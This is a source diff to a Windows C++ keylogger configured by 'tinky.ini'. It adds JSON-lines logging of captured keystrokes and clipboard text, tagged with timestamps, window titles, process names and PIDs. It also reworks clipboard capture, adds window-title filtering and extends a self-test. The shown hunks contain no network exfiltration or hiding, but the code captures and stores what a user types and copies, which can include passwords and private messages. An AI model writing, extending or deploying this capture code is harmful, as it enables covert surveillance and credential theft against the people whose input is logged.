@@ -9,6 +9,7 @@
 //   keylogger::handle_key      classify -> filter -> convert -> append
 //   keylogger::context_muted   cached foreground check, refresh on change
 //   keylogger::flush_current / write_queue / write_block   memory -> disk
+//   keylogger::write_json_record  escaped JSON-lines output
 //   keylogger::reload          live tinky.ini reload
 //   keylogger::run_self_test   synthetic keystrokes through the real pipeline
 //
@@ -322,7 +323,12 @@ public:
         flush_current();
         write_queue();
 
-        if (file_contains(cfg_.log_path, L"hello[ENTER][BACKSPACE][TAB]")) {
+        bool ok = file_contains(cfg_.log_path, L"hello[ENTER][BACKSPACE][TAB]");
+        if (ok && cfg_.json_output) {
+            ok = file_contains(cfg_.log_path, L"\"type\":\"keys\"") &&
+                 file_contains(cfg_.log_path, L"\"text\":\"hello[ENTER][BACKSPACE][TAB]\"");
+        }
+        if (ok) {
             console::out(L"self test: PASS (context, conversion, buffering and log format)");
             (void)::DeleteFileW(cfg_.log_path.c_str());
             return 0;
@@ -497,7 +503,8 @@ private:
             const wchar_t* locked = static_cast<const wchar_t*>(::GlobalLock(handle));
             if (locked != nullptr) {
                 const SIZE_T available = ::GlobalSize(handle) / sizeof(wchar_t);
-                const SIZE_T limit = std::min(available, kClipboardMaxChars + 1);
+                const SIZE_T limit =
+                    (std::min)(available, static_cast<SIZE_T>(kClipboardMaxChars + 1));
                 SIZE_T length = 0;
                 while (length < limit && locked[length] != L'\0') {
                     ++length;
@@ -506,18 +513,8 @@ private:
                     length = kClipboardMaxChars;
                 }
 
-                const int chars = static_cast<int>(length);
-                const int bytes = ::WideCharToMultiByte(CP_UTF8, 0, locked, chars,
-                                                        nullptr, 0, nullptr, nullptr);
-                if (bytes > 0) {
-                    std::string utf8(static_cast<std::size_t>(bytes), '\0');
-                    const int converted = ::WideCharToMultiByte(
-                        CP_UTF8, 0, locked, chars, utf8.data(),
-                        bytes, nullptr, nullptr);
-                    if (converted > 0) {
-                        utf8.resize(static_cast<std::size_t>(converted));
-                        write_clipboard(utf8);
-                    }
+                if (length > 0) {
+                    write_clipboard(std::wstring(locked, length));
                 }
             }
             (void)::GlobalUnlock(handle);
@@ -564,7 +561,8 @@ private:
         ctx_.process = std::move(process);
         ctx_.user    = std::move(account);
         ctx_.muted   = (!ctx_.process.empty() && cfg_.ignores_process(ctx_.process)) ||
-                       (!ctx_.user.empty() && cfg_.ignores_user(ctx_.user));
+                       (!ctx_.user.empty() && cfg_.ignores_user(ctx_.user)) ||
+                       !cfg_.title_allowed(ctx_.title);
     }
 
     void append(std::wstring_view text) {
@@ -599,7 +597,23 @@ private:
         current_.text.reserve(kBufferChars);
     }
 
-    void write_clipboard(std::string_view text) {
+    // One JSON object per record. Escapes are applied to every text field, so
+    // titles and clipboard contents cannot break the JSON syntax.
+    void write_json_record(const SYSTEMTIME& when, std::wstring_view type,
+                           std::wstring_view title, std::wstring_view process,
+                           DWORD pid, std::wstring_view text) {
+        const std::wstring line = std::format(
+            L"{{\"ts\":\"{}\",\"type\":\"{}\",\"title\":\"{}\",\"process\":\"{}\","
+            L"\"pid\":{},\"text\":\"{}\"}}\r\n",
+            text::json_timestamp(when), type, text::json_escape(title),
+            text::json_escape(process), pid, text::json_escape(text));
+        log_file(cfg_.log_path, cfg_.max_size_kb).append(line);
+    }
+
+    void write_clipboard(std::wstring_view text) {
+        if (text.empty()) {
+            return;
+        }
         const HWND foreground = ::GetForegroundWindow();
         flush_current();               // pending keys belong to the old window
         refresh_context(foreground);
@@ -607,6 +621,14 @@ private:
             return;
         }
         const SYSTEMTIME when = text::local_now();
+        const log_file log(cfg_.log_path, cfg_.max_size_kb);
+        log.rotate_if_needed();
+
+        if (cfg_.json_output) {
+            write_json_record(when, L"clipboard", ctx_.title, ctx_.process, ctx_.pid, text);
+            return;
+        }
+
         const std::wstring date = text::format_date(when);
         const std::wstring time = text::format_time(when);
         const std::wstring header =
@@ -615,15 +637,20 @@ private:
                 : std::format(L"[{} {}] - '{}' ({}, pid {})\r\n", date, time, ctx_.title,
                               ctx_.process, ctx_.pid);
 
-        const log_file log(cfg_.log_path, cfg_.max_size_kb);
-        log.rotate_if_needed();
         log.append(header);
         log.append(L"[CLIPBOARD]: ");
-        log.append(text::from_utf8(text));
+        log.append(text);
         log.append(L"\r\n");
     }
 
     void write_block(const block& item) {
+        const log_file log(cfg_.log_path, cfg_.max_size_kb);
+        log.rotate_if_needed();
+        if (cfg_.json_output) {
+            write_json_record(item.when, L"keys", item.title, item.process, item.pid,
+                              item.text);
+            return;
+        }
         const std::wstring date = text::format_date(item.when);
         const std::wstring time = text::format_time(item.when);
         const std::wstring header =
@@ -632,8 +659,6 @@ private:
                 : std::format(L"[{} {}] - '{}' ({}, pid {})\r\n", date, time, item.title,
                               item.process, item.pid);
 
-        const log_file log(cfg_.log_path, cfg_.max_size_kb);
-        log.rotate_if_needed();
         log.append(header);
         log.append(item.text);
         log.append(L"\r\n");
